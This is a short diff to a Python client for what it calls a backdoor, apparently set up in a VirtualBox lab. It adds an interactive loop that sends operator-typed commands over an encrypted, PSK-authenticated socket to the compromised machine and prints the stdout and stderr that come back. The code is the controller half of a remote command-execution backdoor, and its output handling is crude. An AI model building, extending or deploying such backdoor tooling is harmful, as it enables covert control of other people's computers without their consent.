@@ -8,7 +8,7 @@ import struct
 from cryptography.fernet import Fernet
 
 # Configure the client.
-SERVER_HOST = "10.0.2.2"  # VirtualBox NAT address for the Windows host.
+SERVER_HOST = "10.0.2.2"
 SERVER_PORT = 12345
 PSK_ENV_VAR = "BACKDOOR_PSK"
 NONCE_SIZE = 32
@@ -66,6 +66,20 @@ def main() -> None:
             encrypted_message = fernet.encrypt(message.encode("utf-8"))
             client_socket.sendall(struct.pack("!I", len(encrypted_message)) + encrypted_message)
             print(f"Authenticated and sent encrypted message: {message}")
+
+            while True:
+              command = input("Enter command (or 'quit' to exit): ")
+              if command.lower() == 'quit':
+                break
+
+              client_socket.send(command.encode())
+              stdout = client_socket.recv(1024).decode()
+              stderr = client_socket.recv(1024).decode()
+
+              print("Command output:")
+              print(stdout)
+              print(stderr)
+              
     except (ConnectionError, OSError) as error:
         print(f"Failed to connect or authenticate: {error}")
 
